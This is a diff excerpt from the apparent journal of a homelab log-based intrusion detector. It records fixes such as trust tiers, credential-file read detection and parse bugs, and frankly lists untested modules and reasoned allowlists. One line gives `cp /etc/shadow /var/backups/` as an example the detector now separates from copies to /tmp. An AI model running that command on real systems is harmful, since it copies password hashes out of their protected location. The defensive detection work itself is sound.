+- `KNOWN_ROOT_IPS`. Replaced by trust tiers, so a new tailnet peer no longer has to be added by hand. The design was specified in `SECURITY.md` before it was built.
+- The read-vs-write blind spot on credential and cron files. `cp /etc/shadow /var/backups/` is now separable from the same argv to `/tmp`.
+- The `Feb 29` parse abort, and the silently-dropped hex EXECVE argument that had `sh -c` excluded on evidence nobody could see.
+- The Exim-vs-Suricata ranking question, settled by measurement: **neither**. Both reached coverage 1.000 and newly detected nothing.
+
+**Known limitations, recorded rather than fixed:**
+- Days 7–14 of this journal were reconstructed in one sitting on 2026-11-18, not written contemporaneously.
+- Several allowlists are *reasoned* rather than *measured*, and say so in their files: `post_exploitation.BENIGN_SERVICE_PROGRAMS` has a measured core and a reasoned tail, and `persistence.EXPECTED_READERS` is reasoned throughout. A reasoned allowlist is a deliberate hole, not a verified one.
+- Trust tiers, the `su` correlation and `persistence` are **entirely unverified against real data** — the fixture contains no successful root login, one `su` line and zero `su` failures. Verifying the first needs `python3 main.py --live` on the homelab, which this laptop is not.
+- The parser is blind to kernel-level compromise. Across 156,714 lines of two real corpora there were zero OOM kills, zero segfaults and zero netfilter drops, so those rows would be guesses at the spelling of the most important line in the file.
 
 ---
 
